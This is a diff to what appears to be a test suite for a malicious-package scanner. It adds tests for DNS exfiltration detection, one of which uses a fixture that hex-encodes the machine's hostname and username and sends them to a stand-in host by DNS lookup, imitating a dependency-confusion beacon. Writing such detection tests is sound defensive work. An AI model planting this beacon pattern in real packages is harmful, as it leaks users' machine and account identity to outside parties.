@@ -122,3 +122,23 @@ def test_require_of_own_files_is_not_computed(scan):
     r = scan({"package.json": manifest(main="i.js"),
               "i.js": 'var pkg = require(path2.join(__dirname, "package.json"));\n'})
     assert "require-computed" not in rules(r)
+
+
+# --- DNS exfiltration -------------------------------------------------------------
+
+def test_dns_beacon_probe(scan):
+    # Dependency-confusion probes report "I was installed here" through DNS.
+    r = scan({"package.json": manifest(name="acme-internal-api", main="i.js"),
+              "i.js": ("// INERT FIXTURE\nconst dns = require('dns');\n"
+                       "const id = Buffer.from(os.hostname() + ':' + os.userInfo().username).toString('hex');\n"
+                       "dns.lookup(`${id}.probe.example.invalid`, () => {});\n")})
+    assert {"dns-exfil", "chain-dns-beacon"} <= rules(r)
+    assert r.verdict != Verdict.OK
+
+
+def test_ordinary_dns_use_is_ok(scan):
+    r = scan({"package.json": manifest(main="i.js"),
+              "i.js": ("const dns = require('dns');\n"
+                       "dns.lookup(url.hostname, cb);\n"
+                       "dns.resolveSrv(`_mongodb._tcp.${host}`, cb);\n")})
+    assert "dns-exfil" not in rules(r) and r.verdict == Verdict.OK
